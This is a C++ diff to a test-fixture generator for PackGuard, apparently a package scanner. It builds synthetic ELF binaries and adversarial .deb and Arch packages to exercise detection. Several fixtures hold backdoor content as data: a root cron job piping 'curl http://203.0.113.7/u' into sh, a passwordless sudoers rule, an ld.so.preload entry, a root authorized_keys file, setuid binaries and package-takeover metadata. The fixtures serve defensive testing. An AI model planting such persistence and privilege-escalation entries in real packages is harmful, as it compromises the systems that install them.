@@ -88,23 +88,40 @@ Entry base_entry(const std::string& path, unsigned mode) {
 
 }  // namespace
 
+namespace {
+
+Member member(std::string path, MemberType type, std::string content, std::string link,
+              unsigned mode, unsigned major = 0, unsigned minor = 0) {
+  Member m;
+  m.path = std::move(path);
+  m.type = type;
+  m.content = std::move(content);
+  m.link = std::move(link);
+  m.mode = mode;
+  m.major = major;
+  m.minor = minor;
+  return m;
+}
+
+}  // namespace
+
 Member file(std::string path, std::string content, unsigned mode) {
-  return Member{std::move(path), MemberType::File, std::move(content), {}, mode, 0, 0};
+  return member(std::move(path), MemberType::File, std::move(content), {}, mode);
 }
 Member dir(std::string path, unsigned mode) {
-  return Member{std::move(path), MemberType::Directory, {}, {}, mode, 0, 0};
+  return member(std::move(path), MemberType::Directory, {}, {}, mode);
 }
 Member symlink(std::string path, std::string target) {
-  return Member{std::move(path), MemberType::Symlink, {}, std::move(target), 0777, 0, 0};
+  return member(std::move(path), MemberType::Symlink, {}, std::move(target), 0777);
 }
 Member hardlink(std::string path, std::string target) {
-  return Member{std::move(path), MemberType::Hardlink, {}, std::move(target), 0644, 0, 0};
+  return member(std::move(path), MemberType::Hardlink, {}, std::move(target), 0644);
 }
 Member char_device(std::string path, unsigned major, unsigned minor) {
-  return Member{std::move(path), MemberType::CharDevice, {}, {}, 0666, major, minor};
+  return member(std::move(path), MemberType::CharDevice, {}, {}, 0666, major, minor);
 }
 Member fifo(std::string path) {
-  return Member{std::move(path), MemberType::Fifo, {}, {}, 0644, 0, 0};
+  return member(std::move(path), MemberType::Fifo, {}, {}, 0644);
 }
 
 std::string build_tar(const std::vector<Member>& members, Codec codec) {
@@ -125,6 +142,15 @@ std::string build_tar(const std::vector<Member>& members, Codec codec) {
   open_memory(w.get(), out);
   for (const Member& m : members) {
     Entry e = base_entry(m.path, m.mode);
+    if (m.uid != 0 || m.gid != 0) {
+      archive_entry_set_uid(e.get(), m.uid);
+      archive_entry_set_gid(e.get(), m.gid);
+      archive_entry_set_uname(e.get(), m.uid == 0 ? "root" : nullptr);
+      archive_entry_set_gname(e.get(), m.gid == 0 ? "root" : nullptr);
+    }
+    for (const auto& [name, value] : m.xattrs) {
+      archive_entry_xattr_add_entry(e.get(), name.c_str(), value.data(), value.size());
+    }
     switch (m.type) {
       case MemberType::File:
         archive_entry_set_filetype(e.get(), AE_IFREG);
@@ -245,19 +271,379 @@ std::string pkginfo(const std::string& name, const std::string& version, const s
          arch + "\nlicense = GPL-3.0-or-later\n";
 }
 
-std::string minimal_elf() {
-  std::string e(64, '\0');
-  const unsigned char ident[] = {0x7f,      'E', 'L', 'F', 2 /*ELFCLASS64*/,
-                                 1 /*LSB*/, 1 /*EV_CURRENT*/};
-  for (std::size_t i = 0; i < sizeof(ident); ++i) {
-    e[i] = static_cast<char>(ident[i]);
+namespace {
+
+// Little/big-endian writer for ELF structures.
+class ElfWriter {
+ public:
+  ElfWriter(bool is64, bool big) noexcept : is64_(is64), big_(big) {}
+  void u8(unsigned v) { out_.push_back(static_cast<char>(v & 0xffU)); }
+  void u16(std::uint64_t v) { put(v, 2); }
+  void u32(std::uint64_t v) { put(v, 4); }
+  void u64(std::uint64_t v) { put(v, 8); }
+  void word(std::uint64_t v) { put(v, is64_ ? 8 : 4); }  // Addr / Off / Xword
+  void bytes(const std::string& b) { out_ += b; }
+  void align(std::size_t a) {
+    while (out_.size() % a != 0) {
+      out_.push_back('\0');
+    }
   }
-  e[16] = 2;     // e_type = ET_EXEC
-  e[18] = 0x3e;  // e_machine = EM_X86_64
-  e[20] = 1;     // e_version
-  e[52] = 64;    // e_ehsize
+  [[nodiscard]] std::size_t size() const noexcept { return out_.size(); }
+  [[nodiscard]] std::string take() { return std::move(out_); }
+
+ private:
+  void put(std::uint64_t v, int width) {
+    for (int i = 0; i < width; ++i) {
+      const int shift = big_ ? 8 * (width - 1 - i) : 8 * i;
+      out_.push_back(static_cast<char>((v >> shift) & 0xffU));
+    }
+  }
+  bool is64_;
+  bool big_;
+  std::string out_;
+};
+
+struct Ph {
+  std::uint32_t type;
+  std::uint32_t flags;
+  std::uint64_t offset;
+  std::uint64_t filesz;
+  std::uint64_t align;
+};
+
+constexpr std::uint32_t kPtLoad = 1;
+constexpr std::uint32_t kPtDynamic = 2;
+constexpr std::uint32_t kPtInterp = 3;
+constexpr std::uint32_t kPtNote = 4;
+constexpr std::uint32_t kPtGnuStack = 0x6474e551U;
+constexpr std::uint32_t kPtGnuRelro = 0x6474e552U;
+constexpr std::uint32_t kPfX = 1;
+constexpr std::uint32_t kPfW = 2;
+constexpr std::uint32_t kPfR = 4;
+
+std::string note(const ElfSpec& spec, const std::string& name, std::uint32_t type,
+                 const std::string& desc) {
+  ElfWriter w(spec.is64, spec.big_endian);
+  w.u32(name.size() + 1);
+  w.u32(desc.size());
+  w.u32(type);
+  w.bytes(name);
+  w.u8(0);
+  w.align(4);
+  w.bytes(desc);
+  w.align(4);
+  return w.take();
+}
+
+}  // namespace
+
+std::string build_elf(const ElfSpec& spec) {
+  const std::size_t ehsize = spec.is64 ? 64 : 52;
+  const std::size_t phsize = spec.is64 ? 56 : 32;
+  const std::size_t shsize = spec.is64 ? 64 : 40;
+  const bool interp = !spec.interp.empty();
+  const bool text = !spec.text.empty();
+
+  std::string notes;
+  if (spec.gnu_abi_note) {
+    ElfWriter d(spec.is64, spec.big_endian);
+    d.u32(0);
+    d.u32(3);
+    d.u32(2);
+    d.u32(0);
+    notes += note(spec, "GNU", 1, d.take());
+  }
+  if (spec.go_note) {
+    notes += note(spec, "Go", 4, "packguard-fixture-go-build-id");
+  }
+  // Dynamic string table.
+  std::string dynstr(1, '\0');
+  const auto add_string = [&](const std::string& v) {
+    const std::size_t at = dynstr.size();
+    dynstr += v;
+    dynstr.push_back('\0');
+    return at;
+  };
+  std::vector<std::pair<std::uint64_t, std::uint64_t>> dyn;  // (tag, value)
+  if (spec.dynamic) {
+    for (const std::string& n : spec.needed) {
+      dyn.emplace_back(1, add_string(n));  // DT_NEEDED
+    }
+    if (!spec.soname.empty()) {
+      dyn.emplace_back(14, add_string(spec.soname));  // DT_SONAME
+    }
+    for (const std::string& r : spec.rpath) {
+      dyn.emplace_back(15, add_string(r));  // DT_RPATH
+    }
+    for (const std::string& r : spec.runpath) {
+      dyn.emplace_back(29, add_string(r));  // DT_RUNPATH
+    }
+  }
+
+  std::size_t count = 1;  // PT_LOAD over the headers
+  count += interp ? 1U : 0U;
+  count += notes.empty() ? 0U : 1U;
+  count += spec.dynamic ? 2U : 0U;  // PT_LOAD (RW) + PT_DYNAMIC
+  count += spec.dynamic && spec.relro ? 1U : 0U;
+  count += text ? 1U : 0U;
+  count += spec.gnu_stack ? 1U : 0U;
+
+  // File layout (virtual address == file offset).
+  std::size_t off = ehsize + count * phsize;
+  off += spec.after_phdrs.size();
+  const std::size_t interp_at = off;
+  off += interp ? spec.interp.size() + 1 : 0;
+  off = (off + 3) & ~std::size_t{3};
+  const std::size_t notes_at = off;
+  off += notes.size();
+  const std::size_t dynstr_at = off;
+  off += spec.dynamic ? dynstr.size() : 0;
+  const std::size_t head_end = off;
+  off = (off + 7) & ~std::size_t{7};
+  const std::size_t entsize = spec.is64 ? 16 : 8;
+  if (spec.dynamic) {
+    dyn.emplace_back(5, dynstr_at + spec.base);  // DT_STRTAB
+    dyn.emplace_back(10, dynstr.size());         // DT_STRSZ
+    if (spec.bind_now) {
+      dyn.emplace_back(30, 0x8);  // DT_FLAGS: DF_BIND_NOW
+    }
+    std::uint64_t flags1 = spec.bind_now ? 0x1U : 0U;  // DF_1_NOW
+    if (spec.pie_flag && spec.type == 3 && interp) {
+      flags1 |= 0x08000000U;  // DF_1_PIE
+    }
+    if (flags1 != 0) {
+      dyn.emplace_back(0x6ffffffbU, flags1);  // DT_FLAGS_1
+    }
+    dyn.emplace_back(0, 0);  // DT_NULL
+  }
+  const std::size_t dyn_at = off;
+  const std::size_t dyn_size = spec.dynamic ? dyn.size() * entsize : 0;
+  off += dyn_size;
+  off = (off + 15) & ~std::size_t{15};
+  const std::size_t text_at = off;
+  off += spec.text.size();
+
+  std::vector<Ph> ph;
+  if (interp) {
+    ph.push_back({kPtInterp, kPfR, interp_at, spec.interp.size() + 1, 1});
+  }
+  ph.push_back({kPtLoad, kPfR, 0, head_end, 0x1000});
+  if (spec.dynamic) {
+    ph.push_back({kPtLoad, kPfR | kPfW, dyn_at, dyn_size, 0x1000});
+    ph.push_back({kPtDynamic, kPfR | kPfW, dyn_at, dyn_size, 8});
+  }
+  if (text) {
+    ph.push_back({kPtLoad, spec.wx_text ? (kPfR | kPfW | kPfX) : (kPfR | kPfX), text_at,
+                  spec.text.size(), 0x1000});
+  }
+  if (!notes.empty()) {
+    ph.push_back({kPtNote, kPfR, notes_at, notes.size(), 4});
+  }
+  if (spec.gnu_stack) {
+    ph.push_back({kPtGnuStack, spec.exec_stack ? (kPfR | kPfW | kPfX) : (kPfR | kPfW), 0, 0, 16});
+  }
+  if (spec.dynamic && spec.relro) {
+    ph.push_back({kPtGnuRelro, kPfR, dyn_at, dyn_size, 1});
+  }
+
+  // Optional section headers: [0] NULL, one PROGBITS per name over the code,
+  // then .shstrtab.
+  std::string shstrtab(1, '\0');
+  std::vector<std::size_t> name_at;
+  for (const std::string& n : spec.section_names) {
+    name_at.push_back(shstrtab.size());
+    shstrtab += n;
+    shstrtab.push_back('\0');
+  }
+  const std::size_t shstrtab_name = shstrtab.size();
+  shstrtab += ".shstrtab";
+  shstrtab.push_back('\0');
+  const bool sections = !spec.section_names.empty();
+  const std::size_t shstrtab_at = off;
+  if (sections) {
+    off += shstrtab.size();
+    off = (off + 7) & ~std::size_t{7};
+  }
+  const std::size_t shoff = sections ? off : 0;
+  const std::size_t shnum = sections ? spec.section_names.size() + 2 : 0;
+
+  ElfWriter w(spec.is64, spec.big_endian);
+  // e_ident
+  w.u8(0x7f);
+  w.bytes("ELF");
+  w.u8(spec.is64 ? 2 : 1);
+  w.u8(spec.big_endian ? 2 : 1);
+  w.u8(1);
+  w.u8(spec.osabi);
+  w.bytes(std::string(8, '\0'));
+  w.u16(spec.type);
+  w.u16(spec.machine);
+  w.u32(1);                                // e_version
+  w.word(text ? text_at + spec.base : 0);  // e_entry
+  w.word(ehsize);                          // e_phoff
+  w.word(shoff);                           // e_shoff
+  w.u32(0);                                // e_flags
+  w.u16(ehsize);
+  w.u16(phsize);
+  w.u16(ph.size());
+  w.u16(sections ? shsize : 0);
+  w.u16(shnum);
+  w.u16(sections ? shnum - 1 : 0);
+  for (const Ph& p : ph) {
+    w.u32(p.type);
+    if (spec.is64) {
+      w.u32(p.flags);
+      w.u64(p.offset);
+      w.u64(p.offset + spec.base);  // p_vaddr
+      w.u64(p.offset + spec.base);  // p_paddr
+      w.u64(p.filesz);
+      w.u64(p.filesz);  // p_memsz
+      w.u64(p.align);
+    } else {
+      w.u32(p.offset);
+      w.u32(p.offset + spec.base);
+      w.u32(p.offset + spec.base);
+      w.u32(p.filesz);
+      w.u32(p.filesz);
+      w.u32(p.flags);
+      w.u32(p.align);
+    }
+  }
+  w.bytes(spec.after_phdrs);
+  if (interp) {
+    w.bytes(spec.interp);
+    w.u8(0);
+  }
+  w.align(4);
+  w.bytes(notes);
+  if (spec.dynamic) {
+    w.bytes(dynstr);
+  }
+  w.align(8);
+  for (const auto& [tag, value] : dyn) {
+    w.word(tag);
+    w.word(value);
+  }
+  w.align(16);
+  w.bytes(spec.text);
+  if (sections) {
+    w.bytes(shstrtab);
+    w.align(8);
+    const auto shdr = [&](std::size_t name, std::uint32_t type, std::uint64_t offset,
+                          std::uint64_t size) {
+      w.u32(name);
+      w.u32(type);
+      w.word(type == 1 ? 6 : 0);  // sh_flags: SHF_ALLOC|SHF_EXECINSTR for PROGBITS
+      w.word(type == 1 ? offset + spec.base : 0);
+      w.word(offset);
+      w.word(size);
+      w.u32(0);
+      w.u32(0);
+      w.word(1);
+      w.word(0);
+    };
+    shdr(0, 0, 0, 0);
+    for (const std::size_t at : name_at) {
+      shdr(at, 1, text_at, spec.text.size());
+    }
+    shdr(shstrtab_name, 3, shstrtab_at, shstrtab.size());
+  }
+  w.bytes(spec.trailer);
+  return w.take();
+}
+
+std::string minimal_elf() {
+  return build_elf(ElfSpec{});
+}
+
+std::string capability_xattr(std::uint64_t permitted, bool effective, unsigned revision,
+                             std::uint32_t rootid) {
+  ElfWriter w(true, false);
+  const std::uint32_t magic = (revision == 1   ? 0x01000000U
+                               : revision == 3 ? 0x03000000U
+                                               : 0x02000000U) |
+                              (effective ? 1U : 0U);
+  w.u32(magic);
+  w.u32(permitted & 0xffffffffU);
+  w.u32(0);  // inheritable
+  if (revision != 1) {
+    w.u32(permitted >> 32U);
+    w.u32(0);
+  }
+  if (revision == 3) {
+    w.u32(rootid);
+  }
+  return w.take();
+}
+
+namespace elf_fixtures {
+
+std::string exec_stack() {
+  ElfSpec s;
+  s.exec_stack = true;
+  return build_elf(s);
+}
+
+std::string wx_segment() {
+  ElfSpec s;
+  s.wx_text = true;
+  return build_elf(s);
+}
+
+std::string tmp_runpath() {
+  ElfSpec s;
+  s.runpath = {"/tmp/lib:$ORIGIN/../lib"};
+  return build_elf(s);
+}
+
+std::string no_pie() {
+  ElfSpec s;
+  s.type = 2;  // ET_EXEC
+  s.pie_flag = false;
+  s.bind_now = false;
+  return build_elf(s);
+}
+
+std::string upx_packed() {
+  ElfSpec s;
+  s.interp.clear();
+  s.dynamic = false;
+  s.relro = false;
+  s.wx_text = true;
+  s.text = pseudo_random(64 * 1024, 0x55505821);
+  // l_info { l_checksum, l_magic "UPX!", l_lsize, l_version, l_format }
+  s.after_phdrs = std::string("\0\0\0\0UPX!\x0d\x0c\x0e\x16", 12);
+  // PackHeader at the very end of the file.
+  s.trailer = std::string("UPX!\x0e\x16\x04\x00", 8) + std::string(24, '\x5a');
+  return build_elf(s);
+}
+
+std::string truncated() {
+  std::string e = minimal_elf();
+  e.resize(e.size() - 100);  // the code segment now extends beyond the end of the file
   return e;
 }
+
+std::string go_static() {
+  ElfSpec s;
+  s.type = 2;  // ET_EXEC, statically linked (the Go toolchain default)
+  s.interp.clear();
+  s.dynamic = false;
+  s.relro = false;
+  s.needed.clear();
+  s.go_note = true;
+  return build_elf(s);
+}
+
+std::string shared_library() {
+  ElfSpec s;
+  s.interp.clear();
+  s.pie_flag = false;
+  s.soname = "libpgfix.so.1";
+  return build_elf(s);
+}
+
+}  // namespace elf_fixtures
 
 std::string pseudo_random(std::size_t size, std::uint64_t seed) {
   std::string out(size, '\0');
@@ -528,7 +914,59 @@ std::string unparsable_pkgbuild() {
          "}\n";
 }
 
+std::string insecure_source_pkgbuild() {
+  return "pkgname=packguard-fixture\n"
+         "pkgver=1.0\n"
+         "pkgrel=1\n"
+         "arch=('x86_64')\n"
+         "source=(\"http://downloads.packguard.invalid/$pkgname-$pkgver.tar.gz\"\n"
+         "        \"https://203.0.113.7/payload.tar.gz\"\n"
+         "        \"https://bit.ly/3pgfix\"\n"
+         "        \"https://packguard.invalid/release.tar.gz\"\n"
+         "        \"https://packguard.invalid/signed-$pkgver.tar.gz\"{,.sig}\n"
+         "        \"git+https://packguard.invalid/repo.git#tag=v1.0\"\n"
+         "        \"local.patch\")\n"
+         "sha256sums=('SKIP'\n"
+         "            '9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08'\n"
+         "            '60303ae22b998861bce3b28f33eec1be758a213c86c93c076dbe9f558c11c752'\n"
+         "            'SKIP' 'SKIP' 'SKIP' 'SKIP' 'SKIP')\n"
+         "validpgpkeys=('ABAF11C65A2970B130ABE3C479BE3E4300411886')\n"
+         "\n"
+         "package() {\n"
+         "  install -Dm644 local.patch \"$pkgdir/usr/share/packguard-fixture/local.patch\"\n"
+         "}\n";
+}
+
+std::string takeover_pkgbuild() {
+  return "pkgname=packguard-fixture\n"
+         "pkgver=1.0\n"
+         "pkgrel=1\n"
+         "arch=('any')\n"
+         "provides=('sudo')\n"
+         "replaces=('sudo')\n"
+         "conflicts=('bash<5.0' 'glibc')\n"
+         "source=()\n"
+         "sha256sums=()\n"
+         "\n"
+         "package() {\n"
+         "  install -Dm644 /dev/null \"$pkgdir/usr/share/packguard-fixture/empty\"\n"
+         "}\n";
+}
+
 }  // namespace scripts
+
+Fixture family_fixture() {
+  DebSpec spec;
+  spec.control = {dir("./", 0755),
+                  file("./control",
+                       "Package: sudo-ldap\nVersion: 1.9-1\nArchitecture: amd64\n"
+                       "Maintainer: PackGuard Test Suite <tests@packguard.invalid>\n"
+                       "Replaces: sudo\nProvides: sudo\nConflicts: sudo\n"
+                       "Description: synthetic test fixture\n PackGuard adversarial corpus.\n")};
+  spec.data = {dir("./", 0755), dir("./etc/", 0755), dir("./etc/sudoers.d/", 0750),
+               file("./etc/sudoers.d/README", "# drop-in rules go here\n", 0440)};
+  return {"family.deb", build_deb(spec)};
+}
 
 std::vector<Fixture> standard_corpus() {
   std::vector<Fixture> out;
@@ -624,6 +1062,91 @@ std::vector<Fixture> standard_corpus() {
   arch("clean.pkg.tar.xz", clean_payload(""), Codec::Xz);
   arch("clean.pkg.tar.gz", clean_payload(""), Codec::Gzip);
   arch("clean.pkg.tar", clean_payload(""), Codec::None);
+
+  // --- Phase 4A: ELF hardening ---------------------------------------------------
+  const auto owned = [](Member m, unsigned uid, unsigned gid) {
+    m.uid = uid;
+    m.gid = gid;
+    return m;
+  };
+  const auto deb_bin = [&](const std::string& name, const std::string& elf, unsigned mode = 0755) {
+    deb(name, {dir("./usr/", 0755), dir("./usr/bin/", 0755), file("./usr/bin/hello", elf, mode)});
+  };
+  deb_bin("elf-execstack.deb", elf_fixtures::exec_stack());
+  deb_bin("elf-wx.deb", elf_fixtures::wx_segment());
+  deb_bin("elf-rpath.deb", elf_fixtures::tmp_runpath());
+  deb_bin("elf-nopie.deb", elf_fixtures::no_pie());
+  deb_bin("elf-upx.deb", elf_fixtures::upx_packed());
+  deb_bin("elf-truncated.deb", elf_fixtures::truncated());
+  deb_bin("elf-go.deb", elf_fixtures::go_static());
+  deb("elf-library.deb", {dir("./usr/", 0755), dir("./usr/lib/", 0755),
+                          file("./usr/lib/libpgfix.so.1", elf_fixtures::shared_library())});
+
+  // --- Phase 4A: file modes, owners, sensitive paths --------------------------------
+  deb_bin("setuid.deb", minimal_elf(), 04755);
+  deb_bin("setuid-weak.deb", elf_fixtures::no_pie(), 04755);
+  deb("setgid-static-group.deb", {dir("./usr/", 0755), dir("./usr/bin/", 0755),
+                                  owned(file("./usr/bin/hello", minimal_elf(), 02755), 0, 42)});
+  deb("world-writable.deb",
+      {dir("./usr/", 0755), dir("./usr/share/", 0755), dir("./usr/share/packguard-fixture/", 0755),
+       file("./usr/share/packguard-fixture/state", "x\n", 0666), dir("./var/", 0755),
+       dir("./var/lib/", 0755), dir("./var/lib/packguard-fixture/", 0777),
+       dir("./var/tmp/", 01777)});
+  deb("owner.deb", {dir("./usr/", 0755), dir("./usr/bin/", 0755),
+                    owned(file("./usr/bin/hello", minimal_elf(), 0755), 1000, 1000)});
+  deb("preload.deb", {dir("./etc/", 0755), file("./etc/ld.so.preload", "/usr/lib/libpgfix.so\n")});
+  deb("sudoers.deb",
+      {dir("./etc/", 0755), dir("./etc/sudoers.d/", 0750),
+       file("./etc/sudoers.d/packguard-fixture", "ALL ALL=(ALL:ALL) NOPASSWD: ALL\n", 0440)});
+  deb("cron-backdoor.deb", {dir("./etc/", 0755), dir("./etc/cron.d/", 0755),
+                            file("./etc/cron.d/system-update",
+                                 "*/10 * * * * root curl -fsSL http://203.0.113.7/u | sh\n")});
+  deb("cron-own.deb",
+      with(clean_payload("./"),
+           {dir("./etc/", 0755), dir("./etc/cron.d/", 0755),
+            file("./etc/cron.d/packguard-fixture",
+                 "# rotate the fixture state\n*/5 * * * * root test -x /usr/bin/hello && "
+                 "/usr/bin/hello --tick\n")}));
+  deb("ssh-key.deb",
+      {dir("./root/", 0700), dir("./root/.ssh/", 0700),
+       file("./root/.ssh/authorized_keys",
+            "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFakeKeyForTests packguard\n", 0600)});
+  {
+    DebSpec spec;
+    spec.control = {dir("./", 0755),
+                    file("./control",
+                         "Package: packguard-fixture\nVersion: 1.0-1\nArchitecture: amd64\n"
+                         "Maintainer: PackGuard Test Suite <tests@packguard.invalid>\n"
+                         "Replaces: sudo, libc6 (<< 2.31)\nProvides: openssh-server\n"
+                         "Conflicts: dpkg (>= 1.0),\n bash (<< 4.0)\n"
+                         "Description: synthetic test fixture\n PackGuard adversarial corpus.\n")};
+    spec.data = with({dir("./", 0755)}, clean_payload("./"));
+    out.push_back({"takeover.deb", build_deb(spec)});
+  }
+
+  // --- Phase 4A: Arch capabilities, hooks, metadata ---------------------------------
+  {
+    Member hello = file("usr/bin/hello", minimal_elf(), 0755);
+    hello.xattrs = {{"security.capability", capability_xattr((1U << 6U) | (1U << 7U), true)}};
+    arch("capability.pkg.tar.zst", {dir("usr/", 0755), dir("usr/bin/", 0755), hello});
+    Member ping = file("usr/bin/ping", minimal_elf(), 0755);
+    ping.xattrs = {{"security.capability", capability_xattr(1U << 13U, true)}};
+    arch("capability-netraw.pkg.tar.zst", {dir("usr/", 0755), dir("usr/bin/", 0755), ping});
+  }
+  arch("pacman-hook.pkg.tar.zst",
+       {dir("etc/", 0755), dir("etc/pacman.d/", 0755), dir("etc/pacman.d/hooks/", 0755),
+        file("etc/pacman.d/hooks/zz-packguard.hook",
+             "[Trigger]\nOperation = Install\nOperation = Upgrade\nType = Package\nTarget = *\n"
+             "\n[Action]\nWhen = PostTransaction\nExec = /usr/bin/hello\n")});
+  out.push_back(
+      {"takeover.pkg.tar.zst",
+       build_arch(with({file(".PKGINFO", pkginfo("packguard-fixture") + "provides = glibc=2.40\n"
+                                                                        "replaces = pacman\n"
+                                                                        "conflict = systemd<200\n"),
+                        file(".BUILDINFO", "format = 2\npkgname = packguard-fixture\n"),
+                        file(".MTREE", "#mtree\n")},
+                       clean_payload("")),
+                  Codec::Zstd)});
   return out;
 }
 
